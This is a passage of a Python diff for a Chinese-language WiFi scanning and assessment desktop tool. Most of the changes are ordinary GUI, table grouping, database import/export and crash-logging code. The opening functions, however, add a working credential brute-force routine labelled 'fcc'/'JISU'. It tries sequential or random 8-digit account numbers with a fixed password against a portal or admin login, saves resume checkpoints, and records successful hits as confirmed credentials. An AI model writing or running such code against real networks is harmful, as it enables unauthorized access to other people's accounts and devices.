+                f"[fcc] 已将实测可用账号 {JISU_KNOWN_ACCOUNT} 放在候选末尾作为兜底")
+        # 记录归属：优先取表格选中的网络，否则沿用上一次的 JISU 选择
+        ssid, bssid = "JISU", ""
+        sel, _ = self._sec_selected_result(pick=False)
+        if sel:
+            ssid = (sel[0] or ssid)
+            bssid = sel[1] or ""
+        self._sec_agent_state = {
+            "ip": url, "ips": [url], "pws": creds, "idx": 0,
+            "ssid": ssid, "bssid": bssid, "security": "",
+            "checking": False, "cur_pw": "", "cur_user": "",
+            "identity_ok": True, "identity_unknown": True,
+            "bad_ips": [], "mode": "brute",
+            "start_no": start_no, "tried0": tried0, "gen": mode, "count": count}
+        self._jisu_running = True
+        if mode == "rand":
+            self._sec_log_line(
+                f"[fcc] 开始 fcc（随机）：{ssid}，本次 {count} 个随机号码"
+                f"（8 位每位等概率，已试过的自动跳过）+ 1 个兜底账号，"
+                f"已试总数 {tried0}")
+        else:
+            self._sec_log_line(
+                f"[fcc] 开始 fcc：{ssid}，账号 {JISU_ACCOUNT_PREFIX}{nos[0]:08d} ~ "
+                f"{JISU_ACCOUNT_PREFIX}{nos[-1]:08d}，共 {count} 组 + 1 个兜底，"
+                f"口令 {JISU_FIXED_PASSWORD}"
+                "（连续失败可能触发 Portal 限流，可再点按钮停止）")
+        # 确保失败后重新加载页面时会继续下一个候选（未点「打开管理页」时也要生效）
+        if not getattr(self, "_sec_load_hooked", False):
+            self.web.loadFinished.connect(self._sec_agent_on_load)
+            self._sec_load_hooked = True
+        self._sec_agent_try_next()
+
+    @staticmethod
+    def _jisu_random_nos(count, tried, total=10 ** 8):
+        """生成 count 个等概率随机 8 位号码，并排除已尝试过的号码。"""
+        seen = set(tried)
+        out = []
+        while len(out) < count and len(seen) < total:
+            n = secrets.randbelow(total)
+            if n in seen:
+                continue
+            seen.add(n)
+            out.append(n)
+        return out
+
+    def _brute_tried_load(self, prefix):
+        """加载已尝试过的号码集合（随机模式去重用）。"""
+        try:
+            conn = db_connect(self.db_path)
+            conn.execute(
+                "CREATE TABLE IF NOT EXISTS brute_tried ("
+                "prefix TEXT NOT NULL, no INTEGER NOT NULL, "
+                "PRIMARY KEY (prefix, no))")
+            rows = conn.execute(
+                "SELECT no FROM brute_tried WHERE prefix=?", (prefix,)).fetchall()
+            conn.commit()
+            conn.close()
+            return {int(r[0]) for r in rows}
+        except sqlite3.Error:
+            return set()
+
+    def _brute_tried_add(self, prefix, no):
+        """记录一个已尝试过的号码，避免随机模式重复抽样。"""
+        try:
+            conn = db_connect(self.db_path)
+            conn.execute(
+                "CREATE TABLE IF NOT EXISTS brute_tried ("
+                "prefix TEXT NOT NULL, no INTEGER NOT NULL, "
+                "PRIMARY KEY (prefix, no))")
+            conn.execute("INSERT OR IGNORE INTO brute_tried (prefix, no) VALUES (?,?)",
+                         (prefix, int(no)))
+            conn.commit()
+            conn.close()
+        except sqlite3.Error:
+            pass
+
+    def _brute_state_get(self, prefix):
+        """读取撞号断点：(下一个编号, 已尝试数量)。"""
+        try:
+            conn = db_connect(self.db_path)
+            conn.execute(
+                "CREATE TABLE IF NOT EXISTS brute_state ("
+                "prefix TEXT PRIMARY KEY, next_no INTEGER NOT NULL DEFAULT 0, "
+                "tried INTEGER NOT NULL DEFAULT 0, updated_at TEXT)")
+            row = conn.execute(
+                "SELECT next_no, tried FROM brute_state WHERE prefix=?",
+                (prefix,)).fetchone()
+            conn.commit()
+            conn.close()
+            return (int(row[0]), int(row[1])) if row else (0, 0)
+        except sqlite3.Error:
+            return 0, 0
+
+    def _brute_state_set(self, prefix, next_no, tried):
+        """保存撞号断点，供下次点击按钮时自动续撞。"""
+        try:
+            conn = db_connect(self.db_path)
+            conn.execute(
+                "CREATE TABLE IF NOT EXISTS brute_state ("
+                "prefix TEXT PRIMARY KEY, next_no INTEGER NOT NULL DEFAULT 0, "
+                "tried INTEGER NOT NULL DEFAULT 0, updated_at TEXT)")
+            conn.execute(
+                "INSERT INTO brute_state (prefix, next_no, tried, updated_at) "
+                "VALUES (?,?,?,?) ON CONFLICT(prefix) DO UPDATE SET "
+                "next_no=excluded.next_no, tried=excluded.tried, "
+                "updated_at=excluded.updated_at",
+                (prefix, int(next_no), int(tried),
+                 datetime.now().strftime("%Y-%m-%d %H:%M:%S")))
+            conn.commit()
+            conn.close()
+        except sqlite3.Error:
+            pass
+
+    def _jisu_store_group(self, user, pw):
+        """撞号成功：写入经验库，并把所有同名 SSID 记录归并为同一管理账号。"""
+        st = getattr(self, "_sec_agent_state", None) or {}
+        ssid = (st.get("ssid") or "").strip()
+        bssid = st.get("bssid") or ""
+        ip = normalize_admin_url(st.get("ip") or "")
+        self._jisu_running = False
+        # 命中后把断点推进到命中编号之后，下次续撞不会重复
+        try:
+            suffix = user[len(JISU_ACCOUNT_PREFIX):] if user.startswith(JISU_ACCOUNT_PREFIX) else ""
+            if suffix.isdigit():
+                self._brute_tried_add(JISU_ACCOUNT_PREFIX, int(suffix))
+                self._brute_state_set(JISU_ACCOUNT_PREFIX, int(suffix) + 1,
+                                      st.get("tried0", 0) + st.get("idx", 0))
+        except (ValueError, TypeError):
+            pass
+        try:
+            conn = db_connect(self.db_path)
+            self._knowledge_ensure_cols(conn)
+            if bssid:
+                conn.execute(
+                    "INSERT OR IGNORE INTO device_knowledge "
+                    "(bssid, ssid, default_username, default_password, login_ip, "
+                    "confidence, basis, raw, created_at) VALUES (?,?,?,?,?,?,?,?,?)",
+                    (bssid, ssid, user, pw, ip, "confirmed", "JISU fcc 成功", "",
+                     datetime.now().strftime("%Y-%m-%d %H:%M:%S")))
+            stamp = f" | JISU fcc 成功 {datetime.now():%Y-%m-%d %H:%M}"
+            if ssid:
+                n = conn.execute(
+                    "UPDATE device_knowledge SET default_username=?, "
+                    "default_password=?, login_ip=?, confidence='confirmed', "
+                    "basis=IFNULL(basis,'')||? WHERE lower(ssid)=lower(?)",
+                    (user, pw, ip, stamp, ssid)).rowcount
+            else:
+                n = conn.execute(
+                    "UPDATE device_knowledge SET default_username=?, "
+                    "default_password=?, login_ip=?, confidence='confirmed', "
+                    "basis=IFNULL(basis,'')||? WHERE bssid=?",
+                    (user, pw, ip, stamp, bssid)).rowcount
+            conn.commit()
+            conn.close()
+            # 全局经验模型：成功的组合保留并优先
+            self._cred_exp_mark_ok(user, pw, ssid)
+            self._sec_log_line(
+                f"[fcc] 命中：{user} / {pw}，已写入经验库并按同名 SSID "
+                f"'{ssid}' 归并 {n} 条记录（同一管理账号）")
+            try:
+                self.refresh_db_page()
+            except Exception:  # noqa: BLE001
+                pass
+        except sqlite3.Error as e:
+            self._sec_log_line(f"[fcc] 写经验库失败: {e}")
+
     def _sec_log_line(self, msg):
         if getattr(self, "sec_log", None) is None:
             return
@@ -1884,7 +2867,7 @@ class WifiAnalyzerWindow(QMainWindow):
         """读取数据库中的网络并执行非侵入式安全评估。"""
         rows = []
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             rows = conn.execute(
                 "SELECT ssid, bssid, band, channel, security, rssi, is_hidden, "
                 "is_present, last_seen FROM networks ORDER BY is_present DESC, rssi DESC"
@@ -1903,6 +2886,12 @@ class WifiAnalyzerWindow(QMainWindow):
                  present, last_seen, level, grade, notes))
         self.sec_results = results
 
+        # 数据未变化时跳过整表重建，避免同步刷新造成闪烁与卡顿
+        sig = tuple((r[0], r[1], r[3], r[4], r[5], r[7]) for r in results)
+        if getattr(self, "_sec_sig", None) == sig:
+            return
+        self._sec_sig = sig
+
         total = len(results)
         self.sec_summary.setText(
             f"共 {total} 个网络（当前可见 {counts['info'] + counts['low'] + counts['high'] + counts['critical']} 个，"
@@ -1913,51 +2902,205 @@ class WifiAnalyzerWindow(QMainWindow):
             f"<span style='color:{LEVEL_COLORS['info']}'>良好 {counts['info']}</span>")
         self.sec_summary.setTextFormat(Qt.RichText)
 
-        self.sec_table.setRowCount(0)
-        for r in results:
-            ssid, bssid, band, channel, security, rssi, is_hidden, present, last_seen, level, grade, notes = r
-            i = self.sec_table.rowCount()
-            self.sec_table.insertRow(i)
-            cells = [
-                str(ssid or ""), str(bssid or ""), str(band or ""),
-                str(security or ""), str(rssi or ""),
-                f"{LEVEL_CN[level]}({grade})", str(notes or "")]
-            for j, v in enumerate(cells):
-                item = QTableWidgetItem(v)
-                if j == 5:
-                    item.setForeground(
-                        self._color_for(LEVEL_COLORS[level]))
-                    item.setTextAlignment(Qt.AlignCenter)
-                if j == 0 and not present:
-                    item.setForeground(
-                        self._color_for("#8b93a7"))
-                self.sec_table.setItem(i, j, item)
-
-        # 底部说明
+        # 底部说明：已有选中行时保留选中详情，不被覆盖
         off_n = sum(1 for r in results if not r[7])
-        self.sec_detail.setText(
-            f"注：共 {total} 条记录，其中 {off_n} 个网络当前不在线（历史扫描数据，标记灰色）。"
-            f"评估仅基于扫描元数据，口令隐患为默认配置推断，仅供参考。")
+        if not self.sec_table.selectedItems():
+            self.sec_detail.setText(
+                f"注：共 {total} 条记录，其中 {off_n} 个网络当前不在线（历史扫描数据，标记灰色）。"
+                f"评估仅基于扫描元数据，口令隐患为默认配置推断，仅供参考。")
+
+        self._sec_render()
+
+    def _sec_render(self):
+        """渲染评估表：可把同名 SSID 折叠为一行，展开后再选具体接入点。"""
+        results = getattr(self, "sec_results", None) or []
+        grouped = getattr(self, "sec_group", None) is None or self.sec_group.isChecked()
+        self.sec_table.setRowCount(0)
+        self.sec_row_map = []
+        self.sec_row_group = []
+        if not grouped:
+            for idx, r in enumerate(results):
+                self._sec_add_table_row(r, idx, 0)
+            return
+        order, groups = [], {}
+        for idx, r in enumerate(results):
+            key = str(r[0] or "")
+            if key not in groups:
+                groups[key] = []
+                order.append(key)
+            groups[key].append(idx)
+        for key in order:
+            idxs = groups[key]
+            best = max(idxs, key=lambda i: results[i][5] or -999)
+            self._sec_add_group_row(key, idxs, results[best])
+            if key in self.sec_expanded:
+                for i in idxs:
+                    self._sec_add_table_row(results[i], i, 1)
+        # 刷新后保持上一次选中行的高亮
+        last = getattr(self, "_sec_last_bssid", None)
+        if last and last in [str(r[1]) for r in results]:
+            idx = next((i for i, r in enumerate(results) if r[1] == last), -1)
+            if idx in self.sec_row_map:
+                self.sec_table.selectRow(self.sec_row_map.index(idx))
+
+    def _sec_add_group_row(self, ssid, idxs, best):
+        """插入分组行：显示接入点数量与最优信号，行首 ▶/▼ 可展开。"""
+        i = self.sec_table.rowCount()
+        self.sec_table.insertRow(i)
+        self.sec_row_map.append(None)
+        self.sec_row_group.append(ssid)
+        expanded = ssid in self.sec_expanded
+        bssids = sorted({str(self.sec_results[k][1] or "") for k in idxs})
+        secs = sorted({str(self.sec_results[k][4] or "") for k in idxs})
+        level = max((self.sec_results[k][9] for k in idxs),
+                    key=lambda x: ("critical", "high", "low", "info").index(x))
+        grade = {"critical": "D", "high": "C", "low": "B", "info": "A"}[level]
+        cells = [
+            f"{'▼' if expanded else '▶'} {ssid or '(隐藏网络)'}",
+            f"{len(idxs)} 个接入点",
+            str(best[2] or ""),
+            " / ".join(secs),
+            str(best[5] or ""),
+            f"{LEVEL_CN[level]}({grade})",
+            f"点击行首{'收起' if expanded else '展开'}后选择具体设备（登录 IP）；"
+            f"BSSID: {', '.join(bssids[:2])}"
+            + (f" 等 {len(bssids)} 个" if len(bssids) > 2 else "")]
+        for j, v in enumerate(cells):
+            item = QTableWidgetItem(v)
+            fnt = item.font()
+            fnt.setBold(True)
+            item.setFont(fnt)
+            item.setBackground(self._color_for("#1b2333"))
+            if j == 0:
+                item.setForeground(self._color_for("#a5b4fc"))
+            elif j == 5:
+                item.setForeground(self._color_for(LEVEL_COLORS[level]))
+                item.setTextAlignment(Qt.AlignCenter)
+            self.sec_table.setItem(i, j, item)
+
+    def _sec_add_table_row(self, r, idx, level=0):
+        """插入成员行（同名合并展开后带缩进）。"""
+        (ssid, bssid, band, channel, security, rssi, is_hidden,
+         present, last_seen, lvl, grade, notes) = r
+        i = self.sec_table.rowCount()
+        self.sec_table.insertRow(i)
+        self.sec_row_map.append(idx)
+        self.sec_row_group.append(None)
+        cells = [
+            ("    " + str(ssid or "")) if level else str(ssid or ""),
+            str(bssid or ""), str(band or ""),
+            str(security or ""), str(rssi or ""),
+            f"{LEVEL_CN[lvl]}({grade})", str(notes or "")]
+        for j, v in enumerate(cells):
+            item = QTableWidgetItem(v)
+            if j == 5:
+                item.setForeground(self._color_for(LEVEL_COLORS[lvl]))
+                item.setTextAlignment(Qt.AlignCenter)
+            if j == 0 and not present:
+                item.setForeground(self._color_for("#8b93a7"))
+            self.sec_table.setItem(i, j, item)
+
+    def _on_sec_cell_click(self, row, col):
+        """点击分组行：展开/收起该 SSID 下的接入点。"""
+        if not (0 <= row < len(self.sec_row_group)):
+            return
+        key = self.sec_row_group[row]
+        if key is None:
+            return
+        if key in self.sec_expanded:
+            self.sec_expanded.discard(key)
+        else:
+            self.sec_expanded.add(key)
+        self._sec_render()
+
+    def _sec_selected_result(self, pick=False):
+        """当前选中的网络结果 (tuple, index)。
+
+        选中分组行时：pick=True 会弹出选择框，让用户手动指定用哪个接入点/IP。
+        """
+        results = getattr(self, "sec_results", None) or []
+        items = self.sec_table.selectedItems()
+        if not items or not results:
+            return None, -1
+        row = items[0].row()
+        if not (0 <= row < len(self.sec_row_map)):
+            return None, -1
+        idx = self.sec_row_map[row]
+        if idx is None:
+            if not pick:
+                return None, -1
+            idx = self._sec_pick_member(row)
+            if idx < 0:
+                return None, -1
+        if not (0 <= idx < len(results)):
+            return None, -1
+        return results[idx], idx
+
+    def _sec_pick_member(self, row):
+        """分组行 → 让用户手动选择该 SSID 下的具体接入点（含登录 IP）。"""
+        if not (0 <= row < len(self.sec_row_group)):
+            return -1
+        key = self.sec_row_group[row]
+        idxs = [i for i, r in enumerate(self.sec_results)
+                if str(r[0] or "") == key]
+        if not idxs:
+            return -1
+        if len(idxs) == 1:
+            return idxs[0]
+        labels = []
+        for i in idxs:
+            r = self.sec_results[i]
+            ip = self._sec_known_login_ip(r[1], r[0])
+            labels.append(
+                f"{r[1]} · {to_admin_url(ip) if ip else '未登记登录IP'}"
+                f" · 信号 {r[5] or '?'}dBm · {r[2] or ''}")
+        item, ok = QInputDialog.getItem(
+            self, "选择接入点",
+            f"SSID「{key}」共 {len(idxs)} 个接入点，请选择本次使用的设备/IP：",
+            labels, 0, False)
+        if not ok or not item:
+            return -1
+        return idxs[labels.index(item)]
+
+    def _sec_select_result(self, idx):
+        """按结果索引选中对应表格行（分组时自动展开并定位成员行）。"""
+        if not (0 <= idx < len(self.sec_results)):
+            return
+        if idx not in self.sec_row_map:
+            self.sec_expanded.add(str(self.sec_results[idx][0] or ""))
+            self._sec_render()
+        if idx in self.sec_row_map:
+            self.sec_table.selectRow(self.sec_row_map.index(idx))
 
     def _color_for(self, css):
         return QColor(css)
 
     def _on_sec_select(self):
-        """点击评估结果行，显示该网络的完整依据。"""
+        """点击评估结果行，显示该网络的完整依据（分组行显示组概况）。"""
         items = self.sec_table.selectedItems()
         if not items:
             return
         row = items[0].row()
-        if 0 <= row < len(self.sec_results):
-            r = self.sec_results[row]
-            ssid, bssid, band, channel, security, rssi, is_hidden, present, last_seen, level, grade, notes = r
-            self.sec_detail.setText(
-                f"[{LEVEL_CN[level]}({grade})] {ssid or '(隐藏)'} ({bssid})  "
-                f"{band or '?'} 信道{channel or '?'}  加密: {security or '开放'}  "
-                f"信号: {rssi or '?'}dBm  "
-                f"{'在线' if present else '离线'}  最后可见: {last_seen or '?'}\n评估依据: {notes}")
-            self.sec_detail.setStyleSheet(
-                f"color: {LEVEL_COLORS[level]}; font-size: 13px;")
+        r, _ = self._sec_selected_result(pick=False)
+        if r is None:
+            if 0 <= row < len(self.sec_row_group) and self.sec_row_group[row]:
+                key = self.sec_row_group[row]
+                n = sum(1 for x in self.sec_results if str(x[0] or "") == key)
+                self.sec_detail.setText(
+                    f"SSID「{key or '(隐藏)'}」共 {n} 个接入点（同名合并）。\n"
+                    f"点击行首 ▶ 展开后选择具体设备，即可使用该设备的登录 IP 验证。")
+                self.sec_detail.setStyleSheet("color: #a5b4fc; font-size: 13px;")
+            return
+        ssid, bssid, band, channel, security, rssi, is_hidden, present, last_seen, level, grade, notes = r
+        # 记录最近选中的网络，表格刷新后自动恢复选择
+        self._sec_last_bssid = bssid
+        self.sec_detail.setText(
+            f"[{LEVEL_CN[level]}({grade})] {ssid or '(隐藏)'} ({bssid})  "
+            f"{band or '?'} 信道{channel or '?'}  加密: {security or '开放'}  "
+            f"信号: {rssi or '?'}dBm  "
+            f"{'在线' if present else '离线'}  最后可见: {last_seen or '?'}\n评估依据: {notes}")
+        self.sec_detail.setStyleSheet(
+            f"color: {LEVEL_COLORS[level]}; font-size: 13px;")
 
     def export_security_report(self):
         """导出安全评估报告（CSV，带 BOM，含当前 DB 全量评估）。"""
@@ -2001,6 +3144,12 @@ class WifiAnalyzerWindow(QMainWindow):
         head.addSpacing(12)
         head.addWidget(sub)
         head.addStretch(1)
+        btn_export = QPushButton("导出全部数据")
+        btn_export.clicked.connect(self._db_export_all)
+        head.addWidget(btn_export)
+        btn_import = QPushButton("导入数据")
+        btn_import.clicked.connect(self._db_import_all)
+        head.addWidget(btn_import)
         btn_refresh = QPushButton("刷新")
         btn_refresh.clicked.connect(self.refresh_db_page)
         head.addWidget(btn_refresh)
@@ -2252,7 +3401,7 @@ class WifiAnalyzerWindow(QMainWindow):
         is_hidden = 1 if self.db_hidden.isChecked() else 0
         now = wdb.now_str()
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             old = conn.execute(
                 "SELECT bssid FROM networks WHERE bssid=?", (bssid,)).fetchone()
             if old:
@@ -2284,6 +3433,120 @@ class WifiAnalyzerWindow(QMainWindow):
         self.db_hint.setStyleSheet(
             f"color: {'#f87171' if error else '#34d399'};")
 
+    # ---- 数据库全局导出 / 导入 ----
+    def _db_export_all(self):
+        """把整个数据库（网络记录 + 快照历史 + 经验库）导出为独立 .db 文件。"""
+        ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+        default = os.path.join(
+            os.path.dirname(os.path.abspath(self.db_path)),
+            f"wifi_db_export_{ts}.db")
+        path, _ = QFileDialog.getSaveFileName(
+            self, "导出全部数据", default, "SQLite 数据库 (*.db)")
+        if not path:
+            return
+        src = dst = None
+        try:
+            src = db_connect(self.db_path)
+            dst = sqlite3.connect(path)
+            src.backup(dst)
+            dst.commit()
+            n_net = src.execute("SELECT COUNT(*) FROM networks").fetchone()[0]
+            n_hist = src.execute("SELECT COUNT(*) FROM scan_history").fetchone()[0]
+            try:
+                n_know = src.execute(
+                    "SELECT COUNT(*) FROM device_knowledge").fetchone()[0]
+            except sqlite3.Error:
+                n_know = 0
+        except (sqlite3.Error, OSError) as e:
+            self._db_set_hint(f"导出失败: {e}", error=True)
+            return
+        finally:
+            for c in (src, dst):
+                if c is not None:
+                    try:
+                        c.close()
+                    except sqlite3.Error:
+                        pass
+        size = os.path.getsize(path) / 1024
+        self._db_set_hint(
+            f"已导出 {os.path.basename(path)}（{size:.0f} KB）："
+            f"网络 {n_net} 条 / 快照 {n_hist} 条 / 经验 {n_know} 条")
+
+    def _db_import_all(self):
+        """从另一个 .db 文件合并数据（网络记录与经验库按 BSSID 覆盖更新）。"""
+        start_dir = os.path.dirname(os.path.abspath(self.db_path))
+        path, _ = QFileDialog.getOpenFileName(
+            self, "导入数据", start_dir,
+            "SQLite 数据库 (*.db *.sqlite *.sqlite3);;所有文件 (*.*)")
+        if not path:
+            return
+        if os.path.abspath(path) == os.path.abspath(self.db_path):
+            self._db_set_hint("不能导入当前正在使用的数据库文件", error=True)
+            return
+        if QMessageBox.question(
+                self, "导入数据",
+                f"将把 {os.path.basename(path)} 中的网络记录、快照历史与经验库"
+                "合并到当前数据库（同 BSSID 以导入文件为准）。是否继续？"
+        ) != QMessageBox.Yes:
+            return
+        conn = None
+        try:
+            conn = wdb.connect_db(self.db_path)
+            self._knowledge_ensure_cols(conn)
+            conn.execute("ATTACH DATABASE ? AS src", (path,))
+            stats = {}
+            # networks / device_knowledge 以 BSSID 为主键，覆盖合并
+            for table in ("networks", "device_knowledge"):
+                main_cols = [r[1] for r in conn.execute(
+                    f"PRAGMA table_info({table})")]
+                src_cols = [r[1] for r in conn.execute(
+                    f"PRAGMA src.table_info({table})")]
+                cols = [c for c in main_cols if c in src_cols]
+                if not cols:
+                    continue
+                col_sql = ", ".join(cols)
+                conn.execute(
+                    f"INSERT OR REPLACE INTO {table} ({col_sql}) "
+                    f"SELECT {col_sql} FROM src.{table}")
+                stats[table] = conn.execute(
+                    f"SELECT COUNT(*) FROM src.{table}").fetchone()[0]
+            # scan_history 无业务主键，按扫描时间去重后追加
+            try:
+                cols = [c for c in
+                        [r[1] for r in conn.execute("PRAGMA table_info(scan_history)")]
+                        if c in [r[1] for r in conn.execute(
+                            "PRAGMA src.table_info(scan_history)")] and c != "id"]
+                if cols:
+                    col_sql = ", ".join(cols)
+                    before = conn.execute(
+                        "SELECT COUNT(*) FROM scan_history").fetchone()[0]
+                    conn.execute(
+                        f"INSERT INTO scan_history ({col_sql}) "
+                        f"SELECT {col_sql} FROM src.scan_history h "
+                        f"WHERE NOT EXISTS (SELECT 1 FROM main.scan_history m "
+                        f"WHERE m.scanned_at = h.scanned_at)")
+                    stats["scan_history"] = conn.execute(
+                        "SELECT COUNT(*) FROM scan_history").fetchone()[0] - before
+            except sqlite3.Error:
+                pass
+            conn.commit()
+            conn.execute("DETACH DATABASE src")
+        except sqlite3.Error as e:
+            self._db_set_hint(f"导入失败: {e}", error=True)
+            return
+        finally:
+            if conn is not None:
+                try:
+                    conn.close()
+                except sqlite3.Error:
+                    pass
+        self._db_set_hint(
+            f"导入完成：网络 {stats.get('networks', 0)} 条 / "
+            f"经验 {stats.get('device_knowledge', 0)} 条 / "
+            f"新增快照 {stats.get('scan_history', 0)} 条")
+        self.refresh_db_page()
+        self.refresh_all()
+
     def _db_selected_bssids(self, table):
         """取表格当前选中行的 BSSID 列表（第 1 列）。"""
         rows = sorted({idx.row() for idx in table.selectedIndexes()})
@@ -2305,7 +3568,7 @@ class WifiAnalyzerWindow(QMainWindow):
                 "仅删除本地数据库记录，不影响开发板扫描。") != QMessageBox.Yes:
             return
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             conn.executemany("DELETE FROM networks WHERE bssid=?", [(b,) for b in bssids])
             conn.commit()
             conn.close()
@@ -2328,7 +3591,7 @@ class WifiAnalyzerWindow(QMainWindow):
                 "删除后将无法复用已保存的识别结果。") != QMessageBox.Yes:
             return
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             self._knowledge_ensure_cols(conn)
             conn.executemany(
                 "DELETE FROM device_knowledge WHERE bssid=?", [(b,) for b in bssids])
@@ -2396,7 +3659,7 @@ class WifiAnalyzerWindow(QMainWindow):
                 f"确定删除该记录（{bssid}）吗？") != QMessageBox.Yes:
             return
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             conn.execute("DELETE FROM networks WHERE bssid=?", (bssid,))
             conn.commit()
             conn.close()
@@ -2414,7 +3677,7 @@ class WifiAnalyzerWindow(QMainWindow):
                 self, "删除经验", f"确定删除该条经验（{bssid}）吗？") != QMessageBox.Yes:
             return
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             self._knowledge_ensure_cols(conn)
             conn.execute("DELETE FROM device_knowledge WHERE bssid=?", (bssid,))
             conn.commit()
@@ -2450,11 +3713,11 @@ class WifiAnalyzerWindow(QMainWindow):
         model = self.kn_model.text().strip()
         user = self.kn_user.text().strip()
         pwd = self.kn_pwd.text().strip()
-        login_ip = self.kn_login_ip.text().strip()
+        login_ip = normalize_admin_url(self.kn_login_ip.text())
         conf = self.kn_conf.currentText()
         now = wdb.now_str()
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             self._knowledge_ensure_cols(conn)
             old = conn.execute(
                 "SELECT bssid FROM device_knowledge WHERE bssid=?", (bssid,)).fetchone()
@@ -2740,7 +4003,7 @@ class WifiAnalyzerWindow(QMainWindow):
 
     def refresh_stats(self):
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             total, present = conn.execute(
                 "SELECT COUNT(*), SUM(is_present) FROM networks").fetchone()
             total = total or 0
@@ -2768,7 +4031,7 @@ class WifiAnalyzerWindow(QMainWindow):
     def refresh_networks(self):
         f = self._filter_params()
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             sql = ("SELECT bssid, ssid, band, channel, second_channel, rssi, phy_mode, "
                    "security, is_hidden, first_seen, last_seen, seen_count, is_present "
                    "FROM networks WHERE 1=1")
@@ -2863,7 +4126,7 @@ class WifiAnalyzerWindow(QMainWindow):
 
     def _export_rows(self):
         f = self._filter_params()
-        conn = sqlite3.connect(self.db_path, timeout=10)
+        conn = db_connect(self.db_path)
         sql = ("SELECT bssid, ssid, band, channel, second_channel, rssi, phy_mode, "
                "security, is_hidden, first_seen, last_seen, seen_count, is_present "
                "FROM networks WHERE 1=1")
@@ -2925,7 +4188,7 @@ class WifiAnalyzerWindow(QMainWindow):
 
     def dedup(self):
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             dup = conn.execute(
                 "SELECT COUNT(*) FROM (SELECT LOWER(bssid) b FROM networks "
                 "GROUP BY b HAVING COUNT(DISTINCT bssid) > 1)").fetchone()[0]
@@ -2942,27 +4205,112 @@ class WifiAnalyzerWindow(QMainWindow):
             QMessageBox.critical(self, "错误", f"去重失败: {e}")
 
 
+def _fatal(msg):
+    """启动期错误：pythonw 下 stderr 不可见，同时追加到崩溃日志便于排查。"""
+    print(msg)
+    try:
+        with open(os.path.join(tempfile.gettempdir(), "wifi_analyzer_fault.log"),
+                  "a", encoding="utf-8") as f:
+            f.write(f"\n[{datetime.now():%Y-%m-%d %H:%M:%S}] {msg}\n")
+    except OSError:
+        pass
+
+
+def _acquire_single_instance():
+    """Windows 命名互斥体保证单实例；返回 True 表示已有实例在运行。"""
+    global _SINGLE_HANDLE
+    if os.name != "nt":
+        return False
+    try:
+        import ctypes
+        from ctypes import wintypes
+        k32 = ctypes.WinDLL("kernel32", use_last_error=True)
+        k32.CreateMutexW.restype = wintypes.HANDLE
+        k32.CreateMutexW.argtypes = (wintypes.LPVOID, wintypes.BOOL,
+                                     wintypes.LPCWSTR)
+        handle = k32.CreateMutexW(None, False, "Local\\WifiAnalyzerQt")
+        if not handle:
+            return False
+        _SINGLE_HANDLE = handle
+        return ctypes.get_last_error() == 183  # ERROR_ALREADY_EXISTS
+    except Exception:  # noqa: BLE001
+        return False
+
+
+def _raise_existing_window():
+    """把已运行的分析台窗口还原并置前；失败返回 False。"""
+    try:
+        import ctypes
+        from ctypes import wintypes
+        u32 = ctypes.WinDLL("user32", use_last_error=True)
+        u32.FindWindowW.restype = wintypes.HWND
+        u32.FindWindowW.argtypes = (wintypes.LPCWSTR, wintypes.LPCWSTR)
+        u32.ShowWindow.argtypes = (wintypes.HWND, ctypes.c_int)
+        u32.SetForegroundWindow.argtypes = (wintypes.HWND,)
+        hwnd = u32.FindWindowW(None, WINDOW_TITLE)
+        if not hwnd:
+            return False
+        u32.ShowWindow(hwnd, 9)  # SW_RESTORE
+        u32.SetForegroundWindow(hwnd)
+        return True
+    except Exception:  # noqa: BLE001
+        return False
+
+
 def main():
+    # 崩溃取证：pythonw 下 stderr 不可见，把崩溃栈与未捕获异常统一写入日志文件
+    fault_log = os.path.join(tempfile.gettempdir(), "wifi_analyzer_fault.log")
+    try:
+        if os.path.exists(fault_log) and os.path.getsize(fault_log) > 1_000_000:
+            os.replace(fault_log, fault_log + ".1")
+    except OSError:
+        pass
+    try:
+        _fh = open(fault_log, "a", encoding="utf-8", buffering=1)
+        faulthandler.enable(_fh)
+    except OSError:
+        _fh = None
+
+    def _log_exc(exc_type, exc, tb):
+        """未捕获异常写文件，避免界面静默退出后无迹可查。"""
+        text = "".join(traceback.format_exception(exc_type, exc, tb))
+        try:
+            with open(fault_log, "a", encoding="utf-8") as f:
+                f.write(f"\n[{datetime.now():%Y-%m-%d %H:%M:%S}] 未捕获异常\n{text}")
+        except OSError:
+            pass
+
+    sys.excepthook = _log_exc
+
     ap = argparse.ArgumentParser(description="WiFi 本地分析桌面软件（Qt/PySide6，不依赖浏览器）")
     ap.add_argument("--db", default=DEFAULT_DB, help=f"SQLite 数据库路径（默认 {DEFAULT_DB}）")
     args = ap.parse_args()
 
     db_path = ensure_db_path(args.db)
     if not os.path.exists(db_path):
-        print(f"[!] 数据库不存在: {db_path}")
-        print("    请先运行 wifi_scan_db.py collect 采集数据。")
+        _fatal(f"[!] 数据库不存在: {db_path}\n    请先运行 wifi_scan_db.py collect 采集数据。")
         raise SystemExit(1)
 
     conn = sqlite3.connect(db_path, timeout=10)
     try:
         conn.execute("SELECT 1 FROM networks LIMIT 1")
     except sqlite3.Error:
-        print(f"[!] 数据库缺少 networks 表，可能不是扫描数据库: {db_path}")
+        _fatal(f"[!] 数据库缺少 networks 表，可能不是扫描数据库: {db_path}")
         raise SystemExit(1)
     finally:
         conn.close()
 
     app = QApplication(sys.argv)
+
+    # 单实例：已有实例时激活其窗口后退出，避免多开导致数据库并发写入异常
+    if _acquire_single_instance():
+        raised = _raise_existing_window()
+        QMessageBox.information(
+            None, "WiFi 分析台",
+            "分析台已在运行，已切换到已有窗口。" if raised
